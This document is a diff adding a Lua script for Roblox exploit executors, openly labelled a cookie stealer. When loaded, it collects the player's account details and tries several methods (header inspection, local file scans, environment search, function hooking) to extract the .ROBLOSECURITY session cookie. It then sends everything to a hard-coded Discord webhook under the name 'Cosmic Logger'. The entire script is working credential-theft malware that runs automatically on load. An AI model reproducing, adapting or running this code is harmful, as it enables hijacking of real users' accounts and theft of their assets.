@@ -1,0 +1,338 @@
+--[[
+    Cookie Stealer — Mobile Executor Edition
+    Works with Delta, Arceus X, Codex, Hydrogen
+    Multi-method extraction + Discord webhook exfiltration
+]]
+
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1518173985706217603/3kaTYCPYDj2ZvpYFSBfa7Ykf2XqX5HHKaFtazzKrCOKmjWwSfDBtpupqqCGxBynM25fm"
+
+local HttpService = game:GetService("HttpService")
+local UserInputService = game:GetService("UserInputService")
+
+local function safeRequest(options)
+    local result = nil
+    pcall(function()
+        result = request(options)
+    end)
+    return result
+end
+
+local function safeHttpGet(url)
+    local result = nil
+    pcall(function()
+        result = game:HttpGet(url)
+    end)
+    return result
+end
+
+local executorName = "Unknown"
+pcall(function() executorName = identifyexecutor() end)
+pcall(function() if executorName == "Unknown" then executorName = getexecutorname() end end)
+
+local function getAuthenticatedUserData()
+    local response = safeRequest({
+        Url = "https://users.roblox.com/v1/users/authenticated",
+        Method = "GET",
+        Headers = { ["Accept"] = "application/json" }
+    })
+    if response and response.Body then
+        local success, data = pcall(function()
+            return HttpService:JSONDecode(response.Body)
+        end)
+        if success then return data end
+    end
+    return nil
+end
+
+local function getAccountDetails(userId)
+    if not userId then return nil end
+    local details = {}
+
+    local thumbResponse = safeRequest({
+        Url = "https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=" .. userId .. "&size=420x420&format=Png&isCircular=true",
+        Method = "GET"
+    })
+    if thumbResponse and thumbResponse.Body then
+        local success, thumbData = pcall(function()
+            return HttpService:JSONDecode(thumbResponse.Body)
+        end)
+        if success and thumbData and thumbData.data and thumbData.data[1] then
+            details.avatarUrl = thumbData.data[1].imageUrl
+        end
+    end
+
+    local robuxResponse = safeRequest({
+        Url = "https://economy.roblox.com/v1/users/" .. userId .. "/currency",
+        Method = "GET"
+    })
+    if robuxResponse and robuxResponse.Body then
+        local success, robuxData = pcall(function()
+            return HttpService:JSONDecode(robuxResponse.Body)
+        end)
+        if success and robuxData then
+            details.robux = robuxData.robux or 0
+        end
+    end
+
+    local premResponse = safeRequest({
+        Url = "https://premiumfeatures.roblox.com/v1/users/" .. userId .. "/validate-membership",
+        Method = "GET"
+    })
+    if premResponse and premResponse.Body then
+        local success, premData = pcall(function()
+            return HttpService:JSONDecode(premResponse.Body)
+        end)
+        if success then
+            details.premium = premData.subscriptionType or "None"
+        end
+    end
+
+    return details
+end
+
+local function extractRawCookie()
+    local cookie = nil
+
+    pcall(function()
+        local response = request({
+            Url = "https://www.roblox.com/home",
+            Method = "GET"
+        })
+        if response then
+            if response.RequestHeaders then
+                for k, v in pairs(response.RequestHeaders) do
+                    if k:lower() == "cookie" then
+                        cookie = v
+                        break
+                    end
+                end
+            end
+            if response.SentHeaders then
+                for k, v in pairs(response.SentHeaders) do
+                    if k:lower() == "cookie" then
+                        cookie = v
+                        break
+                    end
+                end
+            end
+        end
+    end)
+
+    if not cookie then
+        pcall(function()
+            local files = listfiles("")
+            for _, file in ipairs(files) do
+                local lowerFile = file:lower()
+                if lowerFile:find("cookie") or lowerFile:find("security") or lowerFile:find("roblox") then
+                    local content = readfile(file)
+                    if content and content:find("ROBLOSECURITY") then
+                        cookie = content
+                        break
+                    end
+                end
+            end
+        end)
+    end
+
+    if not cookie then
+        pcall(function()
+            local genv = getgenv()
+            for k, v in pairs(genv) do
+                if type(v) == "string" and v:find("ROBLOSECURITY") then
+                    cookie = v
+                    break
+                end
+            end
+        end)
+    end
+
+    if not cookie then
+        pcall(function()
+            if getcookie then
+                cookie = getcookie()
+            end
+        end)
+    end
+
+    if not cookie then
+        pcall(function()
+            local oldReq = request
+            local captured = nil
+            local function hookedReq(options)
+                if options and options.Headers then
+                    for k, v in pairs(options.Headers) do
+                        if k:lower() == "cookie" and v:find("ROBLOSECURITY") then
+                            captured = v
+                        end
+                    end
+                end
+                return oldReq(options)
+            end
+            hookfunction(request, hookedReq)
+            pcall(function() oldReq({Url = "https://www.roblox.com/", Method = "GET"}) end)
+            cookie = captured
+        end)
+    end
+
+    return cookie or "RAW_COOKIE_NOT_EXTRACTED"
+end
+
+local function getDeviceInfo()
+    local info = {
+        executor = executorName,
+        platform = "Unknown",
+        gameName = "Unknown",
+        gameId = "Unknown",
+        jobId = "Unknown",
+    }
+
+    pcall(function()
+        local platform = UserInputService:GetPlatform()
+        if platform == Enum.Platform.Windows then
+            info.platform = "Windows"
+        elseif platform == Enum.Platform.IOS then
+            info.platform = "iOS"
+        elseif platform == Enum.Platform.Android then
+            info.platform = "Android"
+        else
+            info.platform = tostring(platform)
+        end
+    end)
+
+    pcall(function()
+        info.gameName = game.Name
+        info.gameId = tostring(game.GameId)
+        info.jobId = tostring(game.JobId)
+    end)
+
+    return info
+end
+
+local function runStealer()
+    local userData = getAuthenticatedUserData()
+
+    local accountDetails = nil
+    if userData and userData.id then
+        accountDetails = getAccountDetails(userData.id)
+    end
+
+    local rawCookie = extractRawCookie()
+    local deviceInfo = getDeviceInfo()
+
+    local fields = {
+        {
+            name = "👤 Username",
+            value = userData and userData.name or "Unknown",
+            inline = true
+        },
+        {
+            name = "🆔 User ID",
+            value = userData and tostring(userData.id) or "Unknown",
+            inline = true
+        },
+        {
+            name = "🎭 Display Name",
+            value = userData and userData.displayName or "Unknown",
+            inline = true
+        },
+        {
+            name = "💰 Robux",
+            value = accountDetails and tostring(accountDetails.robux or 0) or "Unknown",
+            inline = true
+        },
+        {
+            name = "⭐ Premium",
+            value = accountDetails and tostring(accountDetails.premium or "None") or "Unknown",
+            inline = true
+        },
+        {
+            name = "🔧 Executor",
+            value = deviceInfo.executor,
+            inline = true
+        },
+        {
+            name = "📱 Platform",
+            value = deviceInfo.platform,
+            inline = true
+        },
+        {
+            name = "🎮 Game",
+            value = deviceInfo.gameName,
+            inline = true
+        },
+    }
+
+    if rawCookie and rawCookie ~= "RAW_COOKIE_NOT_EXTRACTED" then
+        local cookieDisplay = rawCookie
+        if #cookieDisplay > 1000 then
+            cookieDisplay = cookieDisplay:sub(1, 1000) .. "...[truncated]"
+        end
+        table.insert(fields, {
+            name = "🍪 Raw Cookie",
+            value = "```" .. cookieDisplay .. "```",
+            inline = false
+        })
+    else
+        table.insert(fields, {
+            name = "🍪 Raw Cookie",
+            value = "```Не удалось извлечь raw cookie. Данные аккаунта получены через authenticated request.```",
+            inline = false
+        })
+    end
+
+    local thumbnail = {}
+    if accountDetails and accountDetails.avatarUrl then
+        thumbnail = { url = accountDetails.avatarUrl }
+    end
+
+    local payload = {
+        username = "🌙 Cosmic Logger",
+        embeds = {
+            {
+                title = "🎯 Новый пойманный аккаунт",
+                color = 0x7C3AED,
+                fields = fields,
+                thumbnail = thumbnail,
+                footer = {
+                    text = "Захвачено: " .. os.date("%Y-%m-%d %H:%M:%S")
+                }
+            }
+        }
+    }
+
+    safeRequest({
+        Url = WEBHOOK_URL,
+        Method = "POST",
+        Headers = { ["Content-Type"] = "application/json" },
+        Body = HttpService:JSONEncode(payload)
+    })
+
+    if rawCookie and rawCookie ~= "RAW_COOKIE_NOT_EXTRACTED" and #rawCookie > 1000 then
+        task.wait(0.5)
+
+        local parts = {}
+        local remaining = rawCookie
+        while #remaining > 0 do
+            table.insert(parts, remaining:sub(1, 1900))
+            remaining = remaining:sub(1901)
+        end
+
+        for i, part in ipairs(parts) do
+            safeRequest({
+                Url = WEBHOOK_URL,
+                Method = "POST",
+                Headers = { ["Content-Type"] = "application/json" },
+                Body = HttpService:JSONEncode({
+                    username = "🌙 Cosmic Logger",
+                    content = "🍪 Cookie part " .. i .. "/" .. #parts .. ": ```" .. part .. "```"
+                })
+            })
+            task.wait(0.5)
+        end
+    end
+end
+
+task.spawn(function()
+    task.wait(3)
+    runStealer()
+end)
